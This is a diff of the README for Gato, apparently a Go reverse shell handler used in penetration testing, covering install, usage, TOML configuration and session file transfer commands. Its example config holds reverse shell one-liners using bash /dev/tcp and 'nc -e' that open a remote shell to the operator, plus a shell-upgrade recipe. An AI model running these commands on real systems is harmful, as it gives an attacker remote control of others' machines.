@@ -1,123 +1,91 @@
 # Gato - Reverse Shell Handler
 
-Gato is a reverse shell handler with interactive PTY support and file transfer
-capabilities.
+Gato is a reverse shell handler with interactive PTY support and file transfer capabilities.
 
-## Requirements
+## Key Features
 
-- Go 1.21 or later
-- golang.org/x/term
+- **TCP Listener:** Starts a listener on a specified host and port.
+- **Interactive PTY Shell:** Provides a fully interactive pseudo-terminal with raw mode support.
+- **File Transfers:** Upload (`put`) and download (`get`) files using secondary TCP connections.
+- **Built-in Commands:** During an active session, press `Ctrl+Space` to enter command mode and use `get`, `put`, `help`, or `exit`.
+- **Flexible Configuration:** Configure via TOML file or command-line flags.
+- **Reverse Shell Helpers:** List and select from multiple pre-defined reverse shell commands (e.g., `bash`, `nc`).
 
-## Installation
+## Quick Install
 
-```
+```bash
 git clone https://github.com/0xMoonrise/gato
 cd gato
 go build -o gato cmd/gato/main.go
 ```
 
-from go
+Or install directly using Go:
 
-```
+```bash
 go install github.com/0xMoonrise/gato@latest
 ```
 
-## Quick Start
+## Basic Usage
 
-```
+```bash
+# Listen on 0.0.0.0:4242 (default)
 ./gato
+
+# Listen on a specific port
+./gato 8080
+
+# Listen on a specific IP and port
+./gato 10.0.0.1 8080
+
+# Use a specific interface to listen
+./gato -p 8080 -i tun0
+
+# List all available reverse shell helpers
+./gato revers
 ```
 
-This starts a listener on 0.0.0.0:4242 using the default configuration.
-
-## Usage
-
-```
-gato [host] [port] [flags]
-gato [command] [flags]
-```
-
-### Flags
-
-```
--c, --config string   Path to config file (default "config.toml")
--H, --host string     Host to listen on
--p, --port string     Port to listen on
--i, --iface string    Interface for file transfers
--s, --select int      Select reverse shell helper by index
--h, --help            Show help
-```
-
-### Examples
-
-```
-gato                           Listen on 0.0.0.0:4242 (default)
-gato 8080                      Listen on 0.0.0.0:8080
-gato 10.0.0.1 8080             Listen on 10.0.0.1:8080
-gato -p 8080 -i tun0           Listen on 0.0.0.0:8080, use tun0 for transfers
-gato -s 3                      Use reverse shell helper index 3
-gato revers                    List all reverse shell helpers
-gato revers -c /path/cfg.toml  List helpers from custom config
-```
-
-## Configuration
-
-Gato reads configuration from config.toml in the current directory,
-~/.config/gato/config.toml, or /etc/gato/config.toml.
-
-### Example config.toml
+## Example Configuration `config.toml`
 
 ```toml
 [listener]
 host = "0.0.0.0"
-port = "4242"
+port = "9001"
 
 [interface]
 name = "eth0"
 
 [shell]
-method = "auto"
-term = "xterm-256color"
-command = "/bin/bash"
+recipe = [
+    "export SHELL=/bin/bash",
+    "export TERM=xterm",
+    "script -qc /bin/bash /dev/null"
+]
 
 [revers]
 selected = 0
 revers = [
     "bash -i >& /dev/tcp/%s/%s 0>&1",
-    "bash -c \"bash -i >& /dev/tcp/%s/%s 0>&1\"",
     "nc -e /bin/sh %s %s"
 ]
 
 [transfer]
 timeout = 30
-port_start = 0
+port_start = "0"
 ```
 
-## Interactive Commands
+The configuration file is searched in the current directory, `~/.config/gato/`, or `/etc/gato/`.
 
-During an active session, press Ctrl+Space to enter command mode.
+## Shell Recipes
 
-```
->>> get <remote_file>    Download a file from the remote host
->>> put <local_file>     Upload a file to the remote host
->>> help                 Show available commands
->>> exit                 Close the connection
-```
+The `recipe` field under `[shell]` in `config.toml` is an array of commands that are executed sequentially right after a reverse shell connection is established. This allows you to prepare the shell environment before handing control to the user.
 
-Press Ctrl+] to force quit the session at any time.
-Press ESC to cancel command input.
+## Session Commands
 
-## How It Works
+Press `Ctrl+Space` during an active session to enter command mode, then use:
 
-1. Gato starts a TCP listener on the configured host and port.
-2. Upon connection, it spawns an interactive PTY shell on the remote host.
-3. The local terminal is set to raw mode for proper shell interaction.
-4. File transfers use secondary TCP connections over the configured interface.
+- `get <remote_file>`: Download a file from the remote host.
+- `put <local_file>`: Upload a file to the remote host.
+- `help`: Show available commands.
+- `exit`: Close the connection.
 
-## File Transfers
-
-File transfers create a temporary listener on the configured interface. The
-remote host connects back to this listener to send or receive file data.
-
-Transfers are binary and use no encoding overhead. Progress is displayed during
-transfer.
+Press `Ctrl+]` to force quit the session at any time.
